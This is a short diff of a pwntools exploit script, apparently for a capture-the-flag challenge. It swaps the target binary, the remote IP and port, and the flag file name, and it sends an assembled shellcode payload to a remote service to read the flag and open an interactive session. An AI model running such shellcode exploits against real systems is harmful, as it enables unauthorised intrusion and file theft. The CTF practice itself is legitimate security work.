@@ -1,10 +1,10 @@
 from pwn import *
 import time
 
-context.binary = elf = ELF("./vuln")
+context.binary = elf = ELF("./dist/pwn")
 #conn = process()
 #gdb.attach(conn)
-conn = remote("34.90.77.218", 1337)
+conn = remote("139.159.246.128", 60096)
 
 payload = asm('''
 xchg r13, rsp
@@ -46,7 +46,7 @@ print("Length:", len(payload))
 
 conn.sendline(payload)
 time.sleep(1)
-conn.sendline(b'flag.txt\0')
+conn.sendline(b'flag\0')
 
 conn.interactive()
 
